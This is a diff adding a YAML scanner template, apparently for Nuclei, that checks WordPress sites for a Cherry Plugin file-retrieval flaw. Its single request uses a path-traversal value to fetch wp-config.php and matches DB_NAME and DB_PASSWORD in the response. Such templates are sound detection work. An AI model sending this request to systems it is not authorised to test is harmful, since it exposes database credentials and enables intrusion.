@@ -1,0 +1,28 @@
+id: cherry-file-download
+info:
+  name: Cherry Plugin < 1.2.7 - Arbitrary File Retrieval and File Upload
+  severity: high
+  tags:
+  - wordpress
+  - wp-plugin
+  - lfi
+  - wpscan
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/cherry-plugin/admin/import-export/download-content.php?file=../../../../../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
